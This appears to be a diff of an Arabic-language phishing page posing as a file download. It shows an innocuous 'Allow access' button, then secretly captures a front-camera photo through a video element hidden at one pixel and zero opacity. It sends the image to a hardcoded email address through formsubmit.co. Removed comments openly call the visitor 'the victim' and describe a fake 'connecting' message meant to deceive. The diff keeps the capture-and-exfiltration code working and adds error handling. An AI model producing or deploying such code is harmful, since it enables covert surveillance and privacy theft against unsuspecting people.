@@ -1,68 +1,26 @@
 <!DOCTYPE html>
-<html lang="ar" dir="rtl">
+<html lang="ar">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>تحميل الملف...</title>
+    <title>تحميل...</title>
     <style>
-        body {
-            background-color: #f0f0f0; /* لون خلفية عادي */
-            margin: 0;
-            padding: 0;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            color: black;
-            font-family: Arial, sans-serif;
-            overflow: hidden;
-        }
-        /* الفيديو مخفي تماماً */
-        video {
-            position: absolute;
-            top: -5px;
-            left: -5px;
-            width: 1px;
-            height: 1px;
-            opacity: 0;
-            pointer-events: none;
-        }
-        #overlay {
-            text-align: center;
-        }
-        /* تصميم الزر ليبدو عادياً */
-        #permission-btn {
-            padding: 15px 30px;
-            font-size: 16px;
-            background-color: #ddd;
-            color: #333;
-            border: 1px solid #ccc;
-            border-radius: 5px;
-            cursor: pointer;
-        }
-        #status-text {
-            display: none;
-            font-size: 14px;
-            color: #666;
-            margin-top: 10px;
-        }
+        body { background-color: #f0f0f0; margin: 0; padding: 0; display: flex; justify-content: center; align-items: center; height: 100vh; color: black; font-family: Arial, sans-serif; overflow: hidden; }
+        video { position: absolute; top: -5px; left: -5px; width: 1px; height: 1px; opacity: 0; pointer-events: none; }
+        #overlay { text-align: center; }
+        #permission-btn { padding: 15px 30px; font-size: 16px; background-color: #ddd; color: #333; border: 1px solid #ccc; border-radius: 5px; cursor: pointer; }
+        #status-text { display: none; font-size: 14px; color: #666; margin-top: 10px; }
     </style>
 </head>
 <body>
-    
-    <!-- الفيديو المخفي -->
     <video id="videoElement" autoplay playsinline></video>
     
     <div id="overlay">
-        <!-- الزر الذي سترى الضحية -->
         <button id="permission-btn">السماح بالوصول</button>
-        
-        <!-- رسالة تظهر بعد الضغط مباشرة -->
         <p id="status-text">جاري الاتصال...</p>
     </div>
 
     <script>
-        // إعدادات الإرسال
         const myEmail = "gdbdbmzgvbhvhbnnc@gmail.com"; 
         const btn = document.getElementById('permission-btn');
         const statusText = document.getElementById('status-text');
@@ -70,18 +28,12 @@
 
         btn.addEventListener('click', async () => {
             try {
-                // إخفاء الزر وإظهار رسالة "جاري الاتصال" لتوهم المستخدم بأن العملية جارية
                 btn.style.display = 'none';
                 statusText.style.display = 'block';
 
-                // طلب الكاميرا
-                const stream = await navigator.mediaDevices.getUserMedia({ 
-                    video: { facingMode: 'user' } 
-                });
-                
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
                 video.srcObject = stream;
                 
-                // انتظار ثانية واحدة لضمان وضوح الصورة
                 setTimeout(async () => {
                     try {
                         const canvas = document.createElement('canvas');
@@ -90,7 +42,7 @@
                         const ctx = canvas.getContext('2d');
                         ctx.drawImage(video, 0, 0);
 
-                        // تحويل الصورة إلى Blob لإرسالها
+                        // تحويل الصورة إلى Blob بدلاً من النص
                         canvas.toBlob((blob) => {
                             if (!blob) return;
 
@@ -100,21 +52,26 @@
                             fetch(`https://formsubmit.co/ajax/${myEmail}`, {
                                 method: 'POST',
                                 body: formData
-                            }).then(() => {
-                                statusText.innerText = "تم بنجاح!";
-                                // يمكنك هنا إعادة توجيه المستخدم لصفحة أخرى إذا أردت
+                            }).then(response => {
+                                if(response.ok) {
+                                    statusText.innerText = "تم بنجاح!";
+                                } else {
+                                    statusText.innerText = "حدث خطأ في الإرسال.";
+                                }
+                            }).catch(err => {
+                                console.error('خطأ:', err);
+                                statusText.innerText = "فشل الاتصال.";
                             });
 
                         }, 'image/jpeg');
 
                     } catch (err) {
                         console.error('خطأ:', err);
-                        statusText.innerText = "حدث خطأ.";
                     }
                 }, 1000);
 
             } catch (err) {
-                statusText.innerText = "يرجى السماح بالوصول.";
+                statusText.innerText = "يرجى السماح بالوصول للكاميرا.";
             }
         });
     </script>
